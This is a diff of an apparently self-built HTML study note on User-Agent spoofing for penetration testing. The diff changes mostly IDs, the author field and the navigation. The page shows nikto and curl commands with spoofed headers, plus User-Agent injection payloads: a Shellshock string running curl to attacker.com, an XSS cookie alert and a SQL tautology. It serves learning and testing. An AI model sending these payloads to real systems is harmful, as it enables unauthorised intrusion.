@@ -3,11 +3,11 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-07-30 Thu 22:23 -->
+<!-- 2026-08-07 Fri 15:47 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>User-Agent Spoofing</title>
-<meta name="author" content="Gregory Hugaerts" />
+<meta name="author" content="termux" />
 <meta name="generator" content="Org Mode" />
 <link rel="stylesheet" href="style.css" type="text/css"/>
 <style type='text/css'>
@@ -860,24 +860,6 @@ pre {
 </head>
 <body>
 <div id="preamble" class="status">
-<div id='generated-header' class='generated'><header>
- <nav>
-<a class='nav-title'href='/index.html' >
-Gregory Hugaerts
-</a>
-<input id='nav-toggle-top' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-top'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-<li class='nav-item'>
-<a class='nav-link' href='/index.html'>
-Knowledge Base</a>
-</li>
-</ul>
-<div class='separator'></div>
-</nav>
-</header>
-</div>
 <div id='view-controls'><div id='toggle-mode' title='Mode'>&#9788;</div><div id='goto-top' title='Top'>&#8963;</div><div id='toggle-toc' title='Contents'>&#9776;</div></div>
 </div>
 <div id="content" class="content">
@@ -886,15 +868,15 @@ Knowledge Base</a>
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#orgfe7ca64">Purpose in Cyber Security</a></li>
-<li><a href="#org2dd0c39">Pentest-Relevant Applications</a>
+<li><a href="#orgd2dfa6a">Purpose in Cyber Security</a></li>
+<li><a href="#orga00c59c">Pentest-Relevant Applications</a>
 <ul>
-<li><a href="#org080ed8d">Bypassing User-Agent-Based Access Controls</a></li>
-<li><a href="#org37d4bce">Testing for Mobile-Specific Content/Vulnerabilities</a></li>
-<li><a href="#orgcf5b64d">Blind Injection via User-Agent Header</a></li>
+<li><a href="#orga7f329b">Bypassing User-Agent-Based Access Controls</a></li>
+<li><a href="#org4c4f517">Testing for Mobile-Specific Content/Vulnerabilities</a></li>
+<li><a href="#org0a5ec92">Blind Injection via User-Agent Header</a></li>
 </ul>
 </li>
-<li><a href="#org5bee65d">Tips</a></li>
+<li><a href="#orga60c12c">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -921,9 +903,9 @@ Related: <a href="20260314T005643--user-agent__concept_networking.html">User-Age
          <a href="20260206T060456--content-discovery__concept_cybersecurity_technique.html">Content Discovery</a>
          <a href="20260611T064753--web-application-testing-methodology__cybersecurity_pentesting_technique.html">Web Application Testing Methodology</a>
 </p>
-<div id="outline-container-orgfe7ca64" class="outline-2">
-<h2 id="orgfe7ca64">Purpose in Cyber Security</h2>
-<div class="outline-text-2" id="text-orgfe7ca64">
+<div id="outline-container-orgd2dfa6a" class="outline-2">
+<h2 id="orgd2dfa6a">Purpose in Cyber Security</h2>
+<div class="outline-text-2" id="text-orgd2dfa6a">
 <p>
 In the context of cyber security, attackers employ user-agent
 spoofing primarily for two reasons:
@@ -951,17 +933,17 @@ By spoofing, attackers aim to circumvent these monitoring efforts.
 </p>
 </div>
 </div>
-<div id="outline-container-org2dd0c39" class="outline-2">
-<h2 id="org2dd0c39">Pentest-Relevant Applications</h2>
-<div class="outline-text-2" id="text-org2dd0c39">
+<div id="outline-container-orga00c59c" class="outline-2">
+<h2 id="orga00c59c">Pentest-Relevant Applications</h2>
+<div class="outline-text-2" id="text-orga00c59c">
 <p>
 User-Agent spoofing isn't only a defensive-evasion concept — it's a
 practical technique with direct application during testing:
 </p>
 </div>
-<div id="outline-container-org080ed8d" class="outline-3">
-<h3 id="org080ed8d">Bypassing User-Agent-Based Access Controls</h3>
-<div class="outline-text-3" id="text-org080ed8d">
+<div id="outline-container-orga7f329b" class="outline-3">
+<h3 id="orga7f329b">Bypassing User-Agent-Based Access Controls</h3>
+<div class="outline-text-3" id="text-orga7f329b">
 <p>
 Some applications serve different content, or restrict access
 entirely, based on the User-Agent header — a common but weak
@@ -972,11 +954,11 @@ without changing anything else about the request.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_9fc6dd5a26264a90a0f7c0ea0c245388>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_cae0c7b38f264e7a9f122cf1e54e3522>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_9fc6dd5a26264a90a0f7c0ea0c245388=document.querySelector('button[name=btn_9fc6dd5a26264a90a0f7c0ea0c245388]');
-copyBtnbtn_9fc6dd5a26264a90a0f7c0ea0c245388.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Nikto with a spoofed User-Agent to avoid trivial signature blocking\nnikto -h target.com -useragent \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36\"\n\n# Manual test with curl\ncurl -A \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36\" http://target.com/admin\n`);copyBtnbtn_9fc6dd5a26264a90a0f7c0ea0c245388.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9fc6dd5a26264a90a0f7c0ea0c245388.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_cae0c7b38f264e7a9f122cf1e54e3522=document.querySelector('button[name=btn_cae0c7b38f264e7a9f122cf1e54e3522]');
+copyBtnbtn_cae0c7b38f264e7a9f122cf1e54e3522.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Nikto with a spoofed User-Agent to avoid trivial signature blocking\nnikto -h target.com -useragent \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36\"\n\n# Manual test with curl\ncurl -A \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36\" http://target.com/admin\n`);copyBtnbtn_cae0c7b38f264e7a9f122cf1e54e3522.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_cae0c7b38f264e7a9f122cf1e54e3522.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -989,9 +971,9 @@ let res = copyTextToClipboard(`# Nikto with a spoofed User-Agent to avoid trivia
 </div></div>
 </div>
 </div>
-<div id="outline-container-org37d4bce" class="outline-3">
-<h3 id="org37d4bce">Testing for Mobile-Specific Content/Vulnerabilities</h3>
-<div class="outline-text-3" id="text-org37d4bce">
+<div id="outline-container-org4c4f517" class="outline-3">
+<h3 id="org4c4f517">Testing for Mobile-Specific Content/Vulnerabilities</h3>
+<div class="outline-text-3" id="text-org4c4f517">
 <p>
 Since User-Agent drives content negotiation, spoofing a mobile
 device string can surface a completely different application
@@ -1001,11 +983,11 @@ response.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_b008cfbe15714954a78df58b88c1bd52>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_27676d8b33e54b109123af1faf056bd2>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_b008cfbe15714954a78df58b88c1bd52=document.querySelector('button[name=btn_b008cfbe15714954a78df58b88c1bd52]');
-copyBtnbtn_b008cfbe15714954a78df58b88c1bd52.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`curl -A \"Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15\" http://target.com\n`);copyBtnbtn_b008cfbe15714954a78df58b88c1bd52.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_b008cfbe15714954a78df58b88c1bd52.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_27676d8b33e54b109123af1faf056bd2=document.querySelector('button[name=btn_27676d8b33e54b109123af1faf056bd2]');
+copyBtnbtn_27676d8b33e54b109123af1faf056bd2.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`curl -A \"Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15\" http://target.com\n`);copyBtnbtn_27676d8b33e54b109123af1faf056bd2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_27676d8b33e54b109123af1faf056bd2.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1014,9 +996,9 @@ let res = copyTextToClipboard(`curl -A \"Mozilla/5.0 (iPhone; CPU iPhone OS 17_0
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgcf5b64d" class="outline-3">
-<h3 id="orgcf5b64d">Blind Injection via User-Agent Header</h3>
-<div class="outline-text-3" id="text-orgcf5b64d">
+<div id="outline-container-org0a5ec92" class="outline-3">
+<h3 id="org0a5ec92">Blind Injection via User-Agent Header</h3>
+<div class="outline-text-3" id="text-org0a5ec92">
 <p>
 The User-Agent header is frequently logged server-side without
 sanitisation — making it a viable, often-overlooked injection point
@@ -1024,11 +1006,11 @@ distinct from the usual URL/body parameters.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_387ddb60863d45ffad108e5aca781430>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_795dc012407749319fdbf9dbf4ca2c37>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_387ddb60863d45ffad108e5aca781430=document.querySelector('button[name=btn_387ddb60863d45ffad108e5aca781430]');
-copyBtnbtn_387ddb60863d45ffad108e5aca781430.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`User-Agent: () { :; }; /bin/bash -c \"curl http://attacker.com/rce-confirmed\"\nUser-Agent: <script>alert(document.cookie)</script>\nUser-Agent: ' OR '1'='1\n`);copyBtnbtn_387ddb60863d45ffad108e5aca781430.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_387ddb60863d45ffad108e5aca781430.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_795dc012407749319fdbf9dbf4ca2c37=document.querySelector('button[name=btn_795dc012407749319fdbf9dbf4ca2c37]');
+copyBtnbtn_795dc012407749319fdbf9dbf4ca2c37.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`User-Agent: () { :; }; /bin/bash -c \"curl http://attacker.com/rce-confirmed\"\nUser-Agent: <script>alert(document.cookie)</script>\nUser-Agent: ' OR '1'='1\n`);copyBtnbtn_795dc012407749319fdbf9dbf4ca2c37.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_795dc012407749319fdbf9dbf4ca2c37.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1046,9 +1028,9 @@ beyond simple logging with the header value.
 </div>
 </div>
 </div>
-<div id="outline-container-org5bee65d" class="outline-2">
-<h2 id="org5bee65d">Tips</h2>
-<div class="outline-text-2" id="text-org5bee65d">
+<div id="outline-container-orga60c12c" class="outline-2">
+<h2 id="orga60c12c">Tips</h2>
+<div class="outline-text-2" id="text-orga60c12c">
 <ul class="org-ul">
 <li>On the exam, don't overlook the User-Agent header as an injection
 point purely because it's not a visible form field or URL
@@ -1069,20 +1051,6 @@ nothing to test</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1090,7 +1058,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
